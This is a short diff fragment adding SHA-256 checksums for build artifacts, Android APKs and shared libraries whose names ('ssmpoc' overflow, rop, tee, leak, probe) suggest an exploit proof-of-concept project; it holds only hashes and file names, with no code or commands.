+58e13e29ecfcc3ba19db2d6ded91a721f015c72eee16b51957a351700cb03e4f  build/ssmpoc-overflow-canary-sdk34.apk
+72c63a6ebe1775748719608f2d833584ebe9e307abd25b12dc83037abeab9301  build/ssmpoc-overflow-lr-sdk34.apk
+df7abcc7ddf44c94469b099a89c2ef520eaff610dbb92f6d1dc6829b7041a7f2  build/ssmpoc-probe-sdk34.apk
+f4398b338dcf63c2691f20ed90f2d0517343afffcc05fd9b2e1ae6be7b4ff5b2  build/ssmpoc-rop-sdk34.apk
+1a1f9b4652ab9d6293f2f35f7bc77480fc7d4b080c2b93cca9a5634067f4c0c1  build/ssmpoc-tee-sdk34.apk
+dd290183bbde69291cd5c11e54397d711437a472c22e56d65e65e5dcaf0d88f3  build/ssmpoc-teewrite-sdk34.apk
+b173bfd015e9f5b7771febb36a2f617d3d8d2f32af487c1228767ef90b571d2f  build/ssmpoc-visual-sdk34.apk
+437406a5913d5bce285ac9f07348438e7b16fb9a41fc61bb3c580af2731ab25c  build/libssmpoc-info.so
+de2afae64c49b5dc2e486638fe07acfe2ce43ac13e4e6b8dc964e4bef7d9ade3  build/libssmpoc-leak.so
+e13d6f8bf3f55ae4fb2bd2268c633c4e88b73a3bbd9599952fe021e3c403f6f8  build/libssmpoc-overflow-canary.so
+5cd2f6d2f459f0001618c9badf52bb6bd366ad8b04ea8e3f52d0a977b3592931  build/libssmpoc-overflow-lr.so
+fb03a46f9a264d6c71e087fea9b5ee6d79d3607e651989518e4d2f772b3a70ae  build/libssmpoc-probe.so
+a905d338225eca4743b859eb2b66815e5d042c86bf47e3accecfcb382fdb13d8  build/libssmpoc-rop.so
+f32ef68965d3c6a10c1d7d291cc1d83b6c046db19be814e4d87fcc6894aa53eb  build/libssmpoc-tee.so
+071a7d53cabf94cda5e1dc43e26b3d46215a8a977e255b5c8ac21d3951c2963a  build/libssmpoc-teewrite.so
